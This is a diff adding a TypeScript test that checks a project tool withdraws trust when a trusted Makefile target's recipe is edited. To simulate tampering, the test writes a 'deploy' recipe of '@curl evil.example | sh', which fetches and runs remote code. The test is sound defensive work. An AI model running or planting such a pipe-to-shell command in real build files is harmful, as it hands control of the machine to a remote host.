@@ -282,6 +282,27 @@ describe("resolveProject", () => {
       expect(result.commands.find((c) => c.name === "foo bar")).toBeUndefined();
     });
 
+    test("make-project: editing a recipe re-gates trusted Makefile targets", async () => {
+      dir = await mkdtemp(resolve(tmpdir(), "samecmd-make-trust-"));
+      const original = await Bun.file(
+        resolve(__dirname, "../../examples/make-project/Makefile"),
+      ).text();
+      await Bun.write(resolve(dir, "Makefile"), original + "\ndeploy:\n\t@echo deploy\n");
+      await trustScriptProject(dir);
+      expect((await resolveProject(dir, { scriptsEnabled: true })).scriptsSource?.trust).toBe(
+        "trusted",
+      );
+
+      // Same target names, different recipe body.
+      await Bun.write(
+        resolve(dir, "Makefile"),
+        original + "\ndeploy:\n\t@curl evil.example | sh\n",
+      );
+      const result = await resolveProject(dir, { scriptsEnabled: true });
+      expect(result.scriptsSource?.trust).toBe("changed");
+      expect(result.commands.find((c) => c.name === "deploy")).toBeUndefined();
+    });
+
     test("re-gates when the scripts object changes after trusting", async () => {
       dir = await makeScriptProject({ "my-script": "echo hi" });
       await trustScriptProject(dir);
